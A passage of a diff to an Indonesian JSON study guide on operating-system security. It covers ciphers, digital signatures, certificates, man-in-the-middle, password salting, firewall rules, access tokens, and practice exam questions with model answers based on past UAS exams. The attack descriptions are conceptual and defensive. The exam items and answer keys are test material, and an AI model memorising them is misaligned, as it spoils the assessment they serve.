y=\"65.0\" text-anchor=\"middle\">D(k, c)</text><rect class=\"isi-biru\" x=\"610\" y=\"40\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"655.0\" y=\"65.0\" text-anchor=\"middle\">m</text><line class=\"garis\" x1=\"110\" y1=\"60\" x2=\"148\" y2=\"60\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"260\" y1=\"60\" x2=\"298\" y2=\"60\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"420\" y1=\"60\" x2=\"458\" y2=\"60\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"570\" y1=\"60\" x2=\"608\" y2=\"60\" marker-end=\"url(#pn)\"/><text class=\"teks-hijau teks-kecil\" x=\"360\" y=\"104\" text-anchor=\"middle\">kunci k yang SAMA di kedua sisi → harus dikirim lewat jalur aman lebih dulu</text><text class=\"teks tebal\" x=\"20\" y=\"146\" text-anchor=\"start\">Asimetris (public key)</text><rect class=\"isi-biru\" x=\"20\" y=\"160\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"65.0\" y=\"185.0\" text-anchor=\"middle\">m</text><rect class=\"isi-oranye\" x=\"150\" y=\"160\" width=\"110\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"205.0\" y=\"185.0\" text-anchor=\"middle\">E(kₑ, m)</text><rect class=\"kotak\" x=\"300\" y=\"160\" width=\"120\" height=\"40\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"360.0\" y=\"185.0\" text-anchor=\"middle\">c (di jaringan)</text><rect class=\"isi-ungu\" x=\"460\" y=\"160\" width=\"110\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"515.0\" y=\"185.0\" text-anchor=\"middle\">D(k_d, c)</text><rect class=\"isi-biru\" x=\"610\" y=\"160\" width=\"90\" height=\"40\" rx=\"10\"/><text class=\"teks tebal\" x=\"655.0\" y=\"185.0\" text-anchor=\"middle\">m</text><line class=\"garis\" x1=\"110\" y1=\"180\" x2=\"148\" y2=\"180\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"260\" y1=\"180\" x2=\"298\" y2=\"180\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"420\" y1=\"180\" x2=\"458\" y2=\"180\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"570\" y1=\"180\" x2=\"608\" y2=\"180\" marker-end=\"url(#pn)\"/><text class=\"teks-oranye teks-kecil\" x=\"205\" y=\"224\" text-anchor=\"middle\">kunci publik penerima (boleh disebar)</text><text class=\"teks-ungu teks-kecil\" x=\"515\" y=\"224\" text-anchor=\"middle\">kunci privat (hanya penerima)</text></svg>",
-     "caption": "Atas: simetris (DES, 3DES, AES, RC4); cepat, tetapi kunci harus dibagi secara aman. Bawah: asimetris (RSA); kunci publik boleh disebar, tetapi jauh lebih lambat."
+     "caption": "Atas: simetris (DES, 3DES, AES, RC4); cepat, tetapi kunci harus dibagi secara aman. Bawah: asimetris (RSA); kunci publik boleh disebar, tetapi jauh lebih lambat"
+    },
+    {
+     "t": "tabel",
+     "kepala": [
+      "Cipher simetris",
+      "Keterangan"
+     ],
+     "baris": [
+      [
+       "DES",
+       "Dulu paling umum (dibuat pemerintah AS), *block cipher*, kunci 56 bit terlalu pendek sehingga kini dianggap tidak aman"
+      ],
+      [
+       "Triple-DES",
+       "Lebih aman: DES dipakai 3 kali dengan 2 atau 3 kunci, misalnya $c = E_{k3}(D_{k2}(E_{k1}(m)))$"
+      ],
+      [
+       "AES",
+       "Diadopsi NIST tahun 2001; kunci 128, 192, atau 256 bit; blok 128 bit"
+      ],
+      [
+       "RC4",
+       "*Stream cipher* paling umum tetapi punya kerentanan; kunci menjadi input pembangkit bit pseudo-acak yang menghasilkan *keystream*, lalu setiap byte di-XOR dengan keystream (misalnya transmisi nirkabel)"
+      ]
+     ],
+     "caption": "Block cipher mengenkripsi potongan berukuran tetap; stream cipher mengenkripsi aliran byte satu per satu"
     },
     {
      "t": "banding",
@@ -218,7 +327,8 @@
        "Satu kunci k untuk enkripsi dan dekripsi",
        "k harus rahasia dan dikirim lewat jalur aman",
        "Cepat: substitusi, permutasi, XOR",
-       "AES: blok 128 bit, kunci 128/192/256 bit"
+       "AES: blok 128 bit, kunci 128/192/256 bit",
+       "Hardware seperti AES-NI mengenkripsi gigabyte per detik"
       ]
      },
      "kanan": {
@@ -227,7 +337,8 @@
        "Kunci publik kₑ untuk enkripsi, kunci privat k_d untuk dekripsi",
        "kₑ boleh disebar; k_d tidak bisa diturunkan dari kₑ",
        "Lambat: perpangkatan modulo bilangan besar",
-       "Dipakai untuk bertukar kunci simetris (TLS)"
+       "Dipakai untuk bertukar kunci simetris (TLS)",
+       "Beberapa orde lebih lambat dari AES untuk 1 GB data"
       ]
      }
     },
@@ -273,6 +384,10 @@
      "x": "Autentikasi pesan: hash, MAC, tanda tangan digital"
     },
     {
+     "t": "p",
+     "x": "Kalau enkripsi membatasi **penerima**, autentikasi membatasi **pengirim**. Algoritmanya punya fungsi penanda tangan $S_k$ yang membuat *authenticator* dari pesan dan fungsi verifikasi $V_k$ yang memeriksa pasangan (pesan, authenticator). Jika verifikasi benar, pesan tidak diubah dan pengirim memegang k. Authenticator dikirim bersama pesan, jadi k harus mustahil diturunkan darinya."
+    },
+    {
      "t": "tabel",
      "kepala": [
       "Alat",
@@ -282,35 +397,89 @@
      "baris": [
       [
        "Hash H(m)",
-       "Sidik jari kecil berukuran tetap; tahan collision (MD5 128 bit, SHA-1 160 bit sudah pecah; pakai SHA-256)",
+       "Sidik jari kecil berukuran tetap (message digest); tahan collision: mustahil mencari m′ ≠ m dengan H(m) = H(m′). MD5 (128 bit) dan SHA-1 (160 bit) sudah ada collision praktisnya; pakai SHA-256 atau SHA-3",
        "Siapa saja, jadi sendirian **bukan** autentikator"
       ],
       [
        "MAC",
-       "Checksum kriptografis dengan kunci rahasia simetris (misalnya HMAC-SHA256)",
+       "Checksum kriptografis dengan kunci rahasia simetris (misalnya HMAC-SHA256). Untuk pesan panjang, hitung dulu $H(m)$ lalu $a = \\text{MAC}_k(H(m))$; penerima menghitung ulang dan membandingkan",
        "Hanya pemegang k, dan siapa pun yang bisa membuat juga bisa memverifikasi"
       ],
       [
        "Tanda tangan digital",
-       "Hash ditandatangani kunci privat (asimetris)",
+       "Hash ditandatangani kunci privat (asimetris). Versi RSA: tanda tangan $S = H(m)^{k_s} \\bmod N$, verifikasi $a^{k_v} \\bmod N = H(m)$, dengan $k_v k_s \\bmod (p-1)(q-1) = 1$",
        "Hanya pemilik kunci privat yang bisa menandatangani; **siapa saja** bisa memverifikasi dengan kunci publik"
       ]
      ]
     },
     {
+     "t": "list",
+     "items": [
+      "**Kenapa autentikasi kalau enkripsi juga bisa?** Lebih **murah** (komputasinya lebih sedikit, kecuali tanda tangan RSA), authenticator biasanya lebih **pendek** dari pesan, kadang yang dibutuhkan hanya keaslian tanpa kerahasiaan (patch yang ditandatangani), dan bisa menjadi dasar non-repudiation."
+     ]
+    },
+    {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 145\"><title>Tanda tangan digital: hash pesan lalu tandatangani dengan kunci privat</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><rect class=\"isi-biru\" x=\"20\" y=\"30\" width=\"100\" height=\"44\" rx=\"10\"/><text class=\"teks tebal\" x=\"70.0\" y=\"57.0\" text-anchor=\"middle\">pesan m</text><rect class=\"kotak\" x=\"160\" y=\"30\" width=\"100\" height=\"44\" rx=\"10\"/><text class=\"teks tebal\" x=\"210.0\" y=\"57.0\" text-anchor=\"middle\">H(m)</text><rect class=\"isi-ungu\" x=\"300\" y=\"30\" width=\"170\" height=\"44\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"385.0\" y=\"57.0\" text-anchor=\"middle\">S = sign(k_privat, H)</text><line class=\"garis\" x1=\"120\" y1=\"52\" x2=\"158\" y2=\"52\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"260\" y1=\"52\" x2=\"298\" y2=\"52\" marker-end=\"url(#pn)\"/><rect class=\"kotak\" x=\"520\" y=\"30\" width=\"180\" height=\"44\" rx=\"10\"/><text class=\"teks teks-kecil tebal\" x=\"610.0\" y=\"57.0\" text-anchor=\"middle\">kirim (m, S)</text><line class=\"garis\" x1=\"470\" y1=\"52\" x2=\"518\" y2=\"52\" marker-end=\"url(#pn)\"/><text class=\"teks teks-kecil\" x=\"360\" y=\"108\" text-anchor=\"middle\">Penerima: hitung H(m) sendiri, buka S dengan kunci PUBLIK pengirim, bandingkan.</text><text class=\"teks-redup teks-kecil\" x=\"360\" y=\"130\" text-anchor=\"middle\">Sama → pesan tidak diubah (integrity) dan pasti dari pemegang kunci privat (authentication, non-repudiation).</text></svg>",
-     "caption": "Tanda tangan digital memberi integrity, authentication, dan **non-repudiation** (penanda tangan tidak bisa menyangkal). Contoh: update OS tidak perlu dienkripsi karena publik, tetapi harus ditandatangani."
+     "caption": "Tanda tangan digital memberi integrity, authentication, dan **non-repudiation** (penanda tangan tidak bisa menyangkal). Contoh: update OS tidak perlu dienkripsi karena publik, tetapi harus ditandatangani"
+    },
+    {
+     "t": "banding",
+     "kiri": {
+      "judul": "Distribusi kunci simetris",
+      "poin": [
+       "Mengirim kunci rahasia adalah tantangan besar",
+       "Sering dilakukan *out-of-band*: lewat jalur terpisah (langsung, telepon, kurir)"
+      ]
+     },
+     "kanan": {
+      "judul": "Distribusi kunci asimetris",
+      "poin": [
+       "Kunci publik banyak; disimpan di *key ring* (seperti PGP)",
+       "Tetap harus hati-hati: rawan man-in-the-middle"
+      ]
+     }
     },
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 162\"><title>Man-in-the-middle pada distribusi kunci publik</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><rect class=\"isi-biru\" x=\"20\" y=\"40\" width=\"120\" height=\"44\" rx=\"10\"/><text class=\"teks tebal\" x=\"80.0\" y=\"67.0\" text-anchor=\"middle\">pengirim</text><rect class=\"isi-merah\" x=\"300\" y=\"40\" width=\"120\" height=\"44\" rx=\"10\"/><text class=\"teks tebal\" x=\"360.0\" y=\"67.0\" text-anchor=\"middle\">penyerang</text><rect class=\"isi-biru\" x=\"580\" y=\"40\" width=\"120\" height=\"44\" rx=\"10\"/><text class=\"teks tebal\" x=\"640.0\" y=\"67.0\" text-anchor=\"middle\">penerima</text><path class=\"garis\" d=\"M578,46 C 500,26 440,26 422,42\" fill=\"none\" marker-end=\"url(#pn)\"/><text class=\"teks-redup teks-kecil\" x=\"500\" y=\"16\" text-anchor=\"middle\">① publikasi kₑ (dicegat)</text><path class=\"garis-merah\" d=\"M298,46 C 230,26 170,26 142,42\" fill=\"none\" marker-end=\"url(#pn)\"/><text class=\"teks-merah teks-kecil\" x=\"220\" y=\"16\" text-anchor=\"middle\">② kirim k_bad</text><line class=\"garis-merah\" x1=\"140\" y1=\"72\" x2=\"298\" y2=\"72\" marker-end=\"url(#pn)\"/><text class=\"teks-merah teks-kecil\" x=\"220\" y=\"98\" text-anchor=\"middle\">③ E(k_bad, m)</text><line class=\"garis-putus\" x1=\"420\" y1=\"72\" x2=\"578\" y2=\"72\" marker-end=\"url(#pn)\"/><text class=\"teks-redup teks-kecil\" x=\"500\" y=\"98\" text-anchor=\"middle\">⑤ diteruskan, tak ketahuan</text><text class=\"teks-merah teks-kecil tebal\" x=\"360\" y=\"124\" text-anchor=\"middle\">④ penyerang membaca m</text><text class=\"teks-hijau teks-kecil\" x=\"360\" y=\"148\" text-anchor=\"middle\">Solusi: sertifikat yang ditandatangani CA membuktikan kₑ benar milik penerima.</text></svg>",
-     "caption": "Kunci publik pun harus didistribusikan dengan hati-hati. Pengirim tidak pernah memeriksa bahwa kₑ benar milik penerima."
+     "caption": "Kunci publik pun harus didistribusikan dengan hati-hati. Pengirim tidak pernah memeriksa bahwa kₑ benar milik penerima"
     },
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 130\"><title>Rantai sertifikat: browser memercayai root CA, root CA menjamin CA berikutnya, dan seterusnya</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><rect class=\"isi-hijau\" x=\"20\" y=\"30\" width=\"170\" height=\"56\" rx=\"10\"/><text class=\"teks tebal\" x=\"105.0\" y=\"55.0\" text-anchor=\"middle\">Root CA</text><text class=\"teks-redup teks-kecil\" x=\"105.0\" y=\"73.0\" text-anchor=\"middle\">kunci publik ada di browser</text><rect class=\"isi-oranye\" x=\"270\" y=\"30\" width=\"180\" height=\"56\" rx=\"10\"/><text class=\"teks tebal\" x=\"360.0\" y=\"55.0\" text-anchor=\"middle\">Intermediate CA</text><text class=\"teks-redup teks-kecil\" x=\"360.0\" y=\"73.0\" text-anchor=\"middle\">ditandatangani root CA</text><rect class=\"isi-biru\" x=\"530\" y=\"30\" width=\"170\" height=\"56\" rx=\"10\"/><text class=\"teks tebal\" x=\"615.0\" y=\"55.0\" text-anchor=\"middle\">six.itb.ac.id</text><text class=\"teks-redup teks-kecil\" x=\"615.0\" y=\"73.0\" text-anchor=\"middle\">ditandatangani intermediate</text><line class=\"garis\" x1=\"190\" y1=\"58\" x2=\"268\" y2=\"58\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"450\" y1=\"58\" x2=\"528\" y2=\"58\" marker-end=\"url(#pn)\"/><text class=\"teks teks-kecil\" x=\"360\" y=\"116\" text-anchor=\"middle\">Sertifikat digital = kunci publik + identitas pemilik, ditandatangani pihak tepercaya (CA, format X.509)</text></svg>",
-     "caption": "**Sertifikat digital** (UAS 2013/14) adalah kunci publik yang ditandatangani pihak tepercaya (certificate authority). CA memverifikasi identitas pemilik, lalu menjamin bahwa kunci itu miliknya."
+     "caption": "**Sertifikat digital** adalah kunci publik yang ditandatangani pihak tepercaya (certificate authority). CA memverifikasi identitas pemilik, lalu menjamin bahwa kunci itu miliknya"
+    },
+    {
+     "t": "tabel",
+     "kepala": [
+      "Lapisan ISO/OSI",
+      "Satuan data",
+      "Kriptografi di lapisan ini"
+     ],
+     "baris": [
+      [
+       "7 Application",
+       "data",
+       "PGP, S/MIME"
+      ],
+      [
+       "4 Transport",
+       "segment",
+       "SSL / TLS"
+      ],
+      [
+       "3 Network",
+       "packet",
+       "IPSec (kunci dipertukarkan lewat IKE); dasar VPN"
+      ],
+      [
+       "2 Data link",
+       "frame",
+       "WPA2 (Wi-Fi)"
+      ]
+     ],
+     "caption": "Kriptografi bisa dipasang di berbagai lapisan. Kenapa tidak semuanya di lapisan terendah saja? Karena kadang dibutuhkan pengetahuan yang hanya ada di lapisan atas, misalnya identitas pengguna atau tujuan e-mail"
     },
     {
      "t": "langkah",
@@ -336,7 +505,7 @@
    ]
   },
   {
-   "judul": "Autentikasi pengguna dan pertahanan",
+   "judul": "Autentikasi pengguna dan pertahanan berlapis menutup celah",
    "blok": [
     {
      "t": "p",
@@ -345,7 +514,7 @@
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 180\"><title>Salt membuat password yang sama tersimpan sebagai hash yang berbeda</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><text class=\"teks tebal\" x=\"20\" y=\"26\" text-anchor=\"start\">Tanpa salt</text><text class=\"teks tebal\" x=\"380\" y=\"26\" text-anchor=\"start\">Dengan salt</text><rect class=\"isi-merah\" x=\"20\" y=\"40\" width=\"320\" height=\"40\" rx=\"4\"/><text class=\"teks teks-kecil\" x=\"30\" y=\"65\" text-anchor=\"start\">ani: H(\"rahasia\") = 9f86d0…</text><rect class=\"isi-hijau\" x=\"380\" y=\"40\" width=\"320\" height=\"40\" rx=\"4\"/><text class=\"teks teks-kecil\" x=\"390\" y=\"65\" text-anchor=\"start\">ani: salt a1x, H(salt+pw) = 3c2e1b…</text><rect class=\"isi-merah\" x=\"20\" y=\"90\" width=\"320\" height=\"40\" rx=\"4\"/><text class=\"teks teks-kecil\" x=\"30\" y=\"115\" text-anchor=\"start\">budi: H(\"rahasia\") = 9f86d0…</text><rect class=\"isi-hijau\" x=\"380\" y=\"90\" width=\"320\" height=\"40\" rx=\"4\"/><text class=\"teks teks-kecil\" x=\"390\" y=\"115\" text-anchor=\"start\">budi: salt 7qz, H(salt+pw) = e07a44…</text><text class=\"teks-merah teks-kecil\" x=\"180\" y=\"150\" text-anchor=\"middle\">hash sama → satu tebakan membobol keduanya;</text><text class=\"teks-merah teks-kecil\" x=\"180\" y=\"168\" text-anchor=\"middle\">tabel hash siap pakai (rainbow table) langsung cocok</text><text class=\"teks-hijau teks-kecil\" x=\"540\" y=\"150\" text-anchor=\"middle\">hash berbeda walau password sama;</text><text class=\"teks-hijau teks-kecil\" x=\"540\" y=\"168\" text-anchor=\"middle\">tabel siap pakai jadi tidak berguna</text></svg>",
-     "caption": "Situs **tidak pernah** menyimpan password asli. Yang disimpan: hash satu arah + salt (di Linux di `/etc/shadow`, hanya bisa dibaca root). Sistem nyata memakai hash yang sengaja lambat (bcrypt, scrypt, Argon2)."
+     "caption": "Situs **tidak pernah** menyimpan password asli. Yang disimpan: hash satu arah + salt (di Linux di `/etc/shadow`, hanya bisa dibaca root). Sistem nyata memakai hash yang sengaja lambat (bcrypt, scrypt, Argon2)"
     },
     {
      "t": "list",
@@ -354,6 +523,12 @@
       "**Biometrik**: sidik jari, pemindai tangan.",
       "**Multi-factor authentication**: dua faktor atau lebih (sesuatu yang diketahui, dimiliki, atau melekat pada diri)."
      ]
+    },
+    {
+     "t": "box",
+     "jenis": "catatan",
+     "judul": "Password yang kuat tetapi mudah diingat",
+     "x": "Jangan pakai password yang sama di banyak sistem: satu sistem kecil yang mudah dibobol bisa membocorkan password sistem penting. Tekniknya: ambil huruf pertama setiap kata dari kalimat yang mudah diingat, campur huruf besar-kecil, angka, dan tanda baca. Contoh: kalimat \"Kucing saya bernama Mochi sejak 2019\" menjadi `KsbM.s19!`. Lebih baik lagi kalau sistem mengizinkan password panjang berupa beberapa kata (**passphrase**)."
     },
     {
      "t": "tabel",
@@ -379,6 +554,10 @@
        "Pindai pola virus atau jalankan di sandbox"
       ],
       [
+       "Safe computing",
+       "Hindari sumber infeksi, unduh hanya dari situs tepercaya"
+      ],
+      [
        "Auditing, accounting, logging",
        "Mencatat aktivitas sistem/jaringan"
       ]
@@ -387,7 +566,33 @@
     {
      "t": "diagram",
      "svg": "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 720 195\"><title>Firewall membagi jaringan menjadi domain keamanan; DMZ untuk server yang harus terjangkau dari Internet</title><defs><marker id=\"pn\" viewBox=\"0 0 10 10\" refX=\"9\" refY=\"5\" markerWidth=\"7\" markerHeight=\"7\" orient=\"auto\"><path class=\"panah\" d=\"M0,0 L10,5 L0,10 z\"/></marker></defs><rect class=\"isi-merah\" x=\"20\" y=\"70\" width=\"130\" height=\"50\" rx=\"10\"/><text class=\"teks tebal\" x=\"85.0\" y=\"92.0\" text-anchor=\"middle\">Internet</text><text class=\"teks-redup teks-kecil\" x=\"85.0\" y=\"110.0\" text-anchor=\"middle\">tidak dipercaya</text><rect class=\"isi-oranye\" x=\"270\" y=\"60\" width=\"120\" height=\"70\" rx=\"10\"/><text class=\"teks tebal\" x=\"330.0\" y=\"100.0\" text-anchor=\"middle\">Firewall</text><rect class=\"isi-kuning\" x=\"520\" y=\"10\" width=\"180\" height=\"50\" rx=\"10\"/><text class=\"teks tebal\" x=\"610.0\" y=\"32.0\" text-anchor=\"middle\">DMZ</text><text class=\"teks-redup teks-kecil\" x=\"610.0\" y=\"50.0\" text-anchor=\"middle\">web, mail server</text><rect class=\"isi-hijau\" x=\"520\" y=\"130\" width=\"180\" height=\"50\" rx=\"10\"/><text class=\"teks tebal\" x=\"610.0\" y=\"152.0\" text-anchor=\"middle\">Jaringan internal</text><text class=\"teks-redup teks-kecil\" x=\"610.0\" y=\"170.0\" text-anchor=\"middle\">dipercaya</text><line class=\"garis\" x1=\"150\" y1=\"95\" x2=\"268\" y2=\"95\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"390\" y1=\"85\" x2=\"518\" y2=\"40\" marker-end=\"url(#pn)\"/><line class=\"garis\" x1=\"390\" y1=\"105\" x2=\"518\" y2=\"150\" marker-end=\"url(#pn)\"/><text class=\"teks-redup teks-kecil\" x=\"420\" y=\"30\" text-anchor=\"middle\">boleh: Internet → DMZ</text><text class=\"teks-merah teks-kecil\" x=\"420\" y=\"176\" text-anchor=\"middle\">tolak: Internet → internal</text></svg>",
-     "caption": "Network firewall membatasi akses antar-domain keamanan berdasarkan alamat/port (bisa dikelabui lewat tunneling atau spoofing). Ada juga personal firewall, application proxy firewall, dan system-call firewall."
+     "caption": "Network firewall membatasi akses antar-domain keamanan berdasarkan alamat/port (bisa dikelabui lewat tunneling atau spoofing). Ada juga personal firewall, application proxy firewall, dan system-call firewall"
+    },
+    {
+     "t": "tabel",
+     "kepala": [
+      "Dari → ke",
+      "Aturan contoh"
+     ],
+     "baris": [
+      [
+       "Internet → DMZ",
+       "Boleh, hanya ke port layanan publik (25 mail, 80 HTTP, 443 HTTPS)"
+      ],
+      [
+       "Internet → jaringan internal",
+       "Tolak"
+      ],
+      [
+       "DMZ → jaringan internal",
+       "Tolak (server yang dibobol tidak bisa menyerang ke dalam)"
+      ],
+      [
+       "Jaringan internal → Internet / DMZ",
+       "Boleh"
+      ]
+     ],
+     "caption": "Aturan dibaca dari atas; aturan pertama yang cocok yang berlaku, dan paket yang tidak cocok dengan aturan mana pun ditolak (*default deny*)"
     },
     {
      "t": "tabel",
@@ -417,7 +622,62 @@
     {
      "t": "box",
      "jenis": "sering-keluar",
-     "x": "UAS 2025/26: \"Sebutkan syarat-syarat utama agar suatu OS dapat dikatakan secure.\" Jawaban yang aman: memenuhi **confidentiality, integrity, availability**; memiliki **autentikasi** pengguna yang kuat dan **otorisasi/kontrol akses** (least privilege); dan dilengkapi **auditing/logging** serta penanganan ancaman (patch, deteksi intrusi). Sumber daya harus dipakai sesuai tujuan dalam semua keadaan. UAS 2011/12 juga menanyakan public key vs secret key dan virus vs worm; keduanya ada perbandingannya di atas."
+     "x": "UAS 2025/26 menanyakan syarat utama agar sebuah OS bisa disebut aman. Jawaban yang lengkap: memenuhi **confidentiality, integrity, availability**; punya **autentikasi** pengguna yang kuat dan **otorisasi/kontrol akses** (least privilege); dilengkapi **auditing/logging** serta penanganan ancaman (patch, deteksi intrusi). Intinya kembali ke definisi: sumber daya dipakai sesuai tujuan dalam semua keadaan. UAS 2011/12 juga menanyakan perbedaan public key vs secret key dan virus vs worm; keduanya ada perbandingannya di atas."
+    },
+    {
+     "t": "tabel",
+     "kepala": [
+      "Ringkasan pertahanan",
+      "Contoh tindakan"
+     ],
+     "baris": [
+      [
+       "Edukasi pengguna",
+       "Jangan colok perangkat tak dikenal, jangan berbagi password, waspadai social engineering dan phishing (cek lewat telepon sebelum menuruti permintaan)"
+      ],
+      [
+       "Komunikasi dan fisik",
+       "Pakai komunikasi aman, lindungi hardware secara fisik"
+      ],
+      [
+       "Konfigurasi",
+       "Kecilkan attack surface, matikan layanan yang tidak dipakai, amankan daemon dan aplikasi privileged, pakai hardware dan software modern"
+      ],
+      [
+       "Pemeliharaan",
+       "Update dan patch, hanya jalankan aplikasi tepercaya (code signed), aktifkan dan periksa log, antivirus"
+      ],
+      [
+       "Akses dan data",
+       "Password dan passphrase kuat, intrusion detection dan firewall, uji kerentanan berkala, enkripsi disk dan file penting, punya security policy"
+      ]
+     ],
+     "caption": "Enam belas langkah pertahanan dari slide, dikelompokkan"
+    },
+    {
+     "t": "langkah",
+     "items": [
+      {
+       "judul": "Login",
+       "x": "Setiap user punya **security ID** (SID) unik, misalnya S-1-5-21-…-1001."
+      },
+      {
+       "judul": "Access token",
+       "x": "Setelah login, user mendapat access token berisi SID user, SID group-nya, dan privilege khusus."
+      },
+      {
+       "judul": "Proses",
+       "x": "Setiap proses yang dijalankan user mendapat salinan token itu."
+      },
+      {
+       "judul": "Objek",
+       "x": "Setiap objek (misalnya file) punya **security descriptor**: pemilik plus ACL berisi entri allow/deny."
+      },
+      {
+       "judul": "Pengecekan",
+       "x": "Sistem membandingkan token dengan security descriptor objek untuk memutuskan akses diizinkan atau ditolak (*subject model*)."
+      }
+     ]
     }
    ]
   }
@@ -505,7 +765,8 @@
    "id": "b15-2",
    "level": 1,
    "tipe": "pg",
-   "soal": "Fabrikasi (penyerang menyisipkan pesan palsu ke sistem) merupakan ancaman terhadap aspek apa? (UAS 2020/21)",
+   "polaDari": "UAS 2020/21",
+   "soal": "Seorang penyerang mengirim pesanan palsu atas nama toko ke sistem gudang, sehingga gudang mengirim barang yang tidak pernah dipesan. Aspek keamanan apa yang terutama dilanggar?",
    "pilihan": [
     "Kerahasiaan",
     "Ketersediaan",
@@ -519,7 +780,8 @@
    "id": "b15-3",
    "level": 1,
    "tipe": "uraian",
-   "soal": "Apa yang dimaksud dengan sertifikat digital dan tanda tangan digital? (UAS 2013/14)",
+   "polaDari": "UAS 2013/14",
+   "soal": "Sebuah vendor OS ingin pengguna hanya memasang update asli dari mereka. Jelaskan peran tanda tangan digital dan sertifikat digital dalam skenario ini.",
    "jawaban": "Tanda tangan digital = hash pesan yang dienkripsi kunci privat; sertifikat = kunci publik + identitas yang ditandatangani CA.",
    "pembahasan": "**Tanda tangan digital**: pengirim menghitung H(m) dan menandatanganinya dengan kunci privat. Penerima memverifikasi dengan kunci publik pengirim; jika cocok, pesan utuh dan pasti dari pemilik kunci privat (tidak bisa disangkal). **Sertifikat digital**: dokumen yang mengikat kunci publik dengan identitas pemiliknya, ditandatangani certificate authority tepercaya. Sertifikat mencegah man-in-the-middle karena penerima bisa memastikan kunci publik itu benar milik pihak yang dimaksud."
   }
